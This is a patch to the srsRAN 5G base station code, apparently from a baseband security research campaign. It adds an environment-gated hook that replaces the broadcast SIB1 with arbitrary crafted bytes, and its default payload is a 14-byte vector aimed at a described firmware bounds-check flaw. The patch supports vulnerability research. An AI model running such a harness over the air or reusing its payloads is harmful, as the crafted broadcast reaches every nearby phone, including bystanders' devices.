@@ -1,0 +1,164 @@
+From: basescope OTA campaign <quectel@localhost>
+Subject: [PATCH] SIB1 broadcast hook -- for the NOT-reproduced bcch-* vectors only
+
+Reproduces: nothing (kept so the negative results in the writeups are re-checkable)
+Payload:    n/a -- SRSRAN_SIB1_INJECT_HEX
+Run:        SRSRAN_SIB1_INJECT=1 SRSRAN_SIB1_INJECT_HEX=<hex>
+
+NOTE: this reproduces NO confirmed finding.  It hooks pack_all_bcch_dl_sch_msgs()
+      (the real broadcast path; pack_sib1() only feeds F1AP) and exists so the
+      bcch-* negative results can be re-verified.
+---
+diff --git a/lib/du/du_high/du_manager/converters/asn1_sys_info_packer.cpp b/lib/du/du_high/du_manager/converters/asn1_sys_info_packer.cpp
+index b8a4cc8..9a58b3d 100644
+--- a/lib/du/du_high/du_manager/converters/asn1_sys_info_packer.cpp
++++ b/lib/du/du_high/du_manager/converters/asn1_sys_info_packer.cpp
+@@ -29,10 +29,91 @@
+ #include "srsran/du/du_cell_config.h"
+ #include "srsran/du/du_high/du_manager/cbs/cbs_encoder.h"
+ #include "srsran/ran/band_helper.h"
++#include <cctype>
++#include <cstdio>
++#include <cstdlib>
++#include <string>
++#include <string_view>
++#include <vector>
+ 
+ using namespace srsran;
+ using namespace srs_du;
+ 
++namespace {
++
++/// Research harness: env-gated replacement of the packed SIB1 with raw, externally
++/// crafted bytes, for replaying basescope BCCH reproducers over the air.
++///
++/// Unlike the DL-CCCH hook (SRSRAN_RRC_INJECT, see rrc_ue_message_senders.cpp) there is
++/// no shot count: SIB1 is packed ONCE at cell configuration and then broadcast on BCCH
++/// for as long as the cell is up, so an armed gNB transmits the crafted SIB1 continuously
++/// to every UE that reads BCCH. No attach has to be timed; the UE trips it while camping.
++/// Restart the gNB without the gate to go back to a real SIB1.
++///
++///   SRSRAN_SIB1_INJECT=1           master gate (absent/0 -> no effect whatsoever)
++///   SRSRAN_SIB1_INJECT_HEX=<hex>   payload bytes; default = basescope "bcch-guard"
++///
++/// Default 10 02 08 00 10 00 00 00 04 00 00 00 00 60 is basescope vector `bcch-guard`:
++/// 14 bytes reaching FUN_901b96e2, the CHECKED twin of the bcch-oob reader whose bound is
++/// computed wrong -- `cmp.w r3, r0, lsl #3` truncates the top three bits of a shifted
++/// 32-bit length, so a request passes a guard that should reject it.
++/// The "DU-MNG" tag is not among the loggers the gnb app configures, so a freshly
++/// fetched logger has no level set and every message is silently dropped. Force it,
++/// otherwise an armed injection is indistinguishable from one that never fired.
++srslog::basic_logger& inject_logger()
++{
++  static srslog::basic_logger& logger = [] () -> srslog::basic_logger& {
++    srslog::basic_logger& l = srslog::fetch_basic_logger("DU-MNG");
++    l.set_level(srslog::basic_levels::warning);
++    return l;
++  }();
++  return logger;
++}
++
++std::vector<uint8_t> sib1_injection_payload()
++{
++  static const std::vector<uint8_t> payload = [] {
++    std::vector<uint8_t> out;
++    const char*          gate = std::getenv("SRSRAN_SIB1_INJECT");
++    if (gate == nullptr or std::string_view(gate) == "0") {
++      return out;
++    }
++    srslog::basic_logger& logger = inject_logger();
++
++    std::string hex = "1002080010000000040000000060";
++    if (const char* h = std::getenv("SRSRAN_SIB1_INJECT_HEX")) {
++      hex = h;
++    }
++    if (hex.empty() or hex.size() % 2 != 0) {
++      logger.error("SIB1 injection disabled. Cause: SRSRAN_SIB1_INJECT_HEX must be an even number of hex digits.");
++      return out;
++    }
++    out.reserve(hex.size() / 2);
++    for (size_t i = 0; i < hex.size(); i += 2) {
++      const std::string byte_str = hex.substr(i, 2);
++      if (not std::isxdigit(static_cast<unsigned char>(byte_str[0])) or
++          not std::isxdigit(static_cast<unsigned char>(byte_str[1]))) {
++        logger.error("SIB1 injection disabled. Cause: '{}' is not valid hex.", hex);
++        out.clear();
++        return out;
++      }
++      out.push_back(static_cast<uint8_t>(std::strtoul(byte_str.c_str(), nullptr, 16)));
++    }
++    logger.warning("*** SIB1 INJECTION ARMED *** every broadcast SIB1 is replaced by {} crafted bytes ({:02x}). "
++                   "This is not a valid SIB1; UEs cannot camp on this cell.",
++                   out.size(),
++                   fmt::join(out, ""));
++    // srslog sinks are not necessarily up at cell-configuration time, and a dropped
++    // message makes an armed injection look exactly like one that never fired.
++    std::fprintf(stderr, "*** SIB1 INJECTION ARMED *** %zu crafted bytes\n", out.size());
++    std::fflush(stderr);
++    return out;
++  }();
++  return payload;
++}
++
++} // namespace
++
+ byte_buffer asn1_packer::pack_mib(const du_cell_config& du_cfg)
+ {
+   using namespace asn1::rrc_nr;
+@@ -504,6 +585,22 @@ byte_buffer asn1_packer::pack_sib1(const du_cell_config& du_cfg, std::string* js
+     sib1.to_json(js);
+     *js_str = js.to_string();
+   }
++
++  // Research hook: broadcast the crafted payload instead of the packed SIB1. Inert unless
++  // SRSRAN_SIB1_INJECT=1; see sib1_injection_payload() above.
++  const std::vector<uint8_t>& crafted = sib1_injection_payload();
++  if (not crafted.empty()) {
++    auto crafted_buf = byte_buffer::create(span<const uint8_t>(crafted.data(), crafted.size()));
++    if (crafted_buf.has_value()) {
++      inject_logger().warning(
++          "*** SIB1 INJECTION *** replacing a {}-byte SIB1 with {} crafted bytes on BCCH.",
++          buf.length(),
++          crafted.size());
++      return std::move(crafted_buf.value());
++    }
++    inject_logger().error(
++        "SIB1 injection skipped. Cause: could not allocate a byte_buffer for the crafted payload.");
++  }
+   return buf;
+ }
+ 
+@@ -837,6 +934,33 @@ std::vector<bcch_dl_sch_payload_type> asn1_packer::pack_all_bcch_dl_sch_msgs(con
+ 
+     bcch_dl_sch_payload_type packed_sib(1);
+     pack_si_message(packed_sib.front(), msg);
++
++    // Research hook: broadcast the crafted payload instead of the packed BCCH-DL-SCH
++    // message carrying SIB1. This is the path the cell actually broadcasts -- add_cell()
++    // takes bcch_msgs[0].front() as si_cfg.sib1, whereas asn1_packer::pack_sib1() only
++    // feeds F1AP served-cell info and the re-pack on reconfiguration. Inert unless
++    // SRSRAN_SIB1_INJECT=1; see sib1_injection_payload() above.
++    const std::vector<uint8_t>& crafted = sib1_injection_payload();
++    if (not crafted.empty()) {
++      auto crafted_buf = byte_buffer::create(span<const uint8_t>(crafted.data(), crafted.size()));
++      if (crafted_buf.has_value()) {
++        inject_logger().warning(
++            "*** SIB1 INJECTION *** broadcasting {} crafted bytes in place of the {}-byte BCCH-DL-SCH SIB1 message.",
++            crafted.size(),
++            packed_sib.front().length());
++        std::fprintf(stderr,
++                     "*** SIB1 INJECTION *** broadcasting %zu crafted bytes in place of the %u-byte BCCH-DL-SCH "
++                     "SIB1 message\n",
++                     crafted.size(),
++                     (unsigned)packed_sib.front().length());
++        std::fflush(stderr);
++        packed_sib.front() = std::move(crafted_buf.value());
++      } else {
++        inject_logger().error(
++            "SIB1 injection skipped. Cause: could not allocate a byte_buffer for the crafted payload.");
++      }
++    }
++
+     msgs.emplace_back(std::move(packed_sib));
+   }
+ 
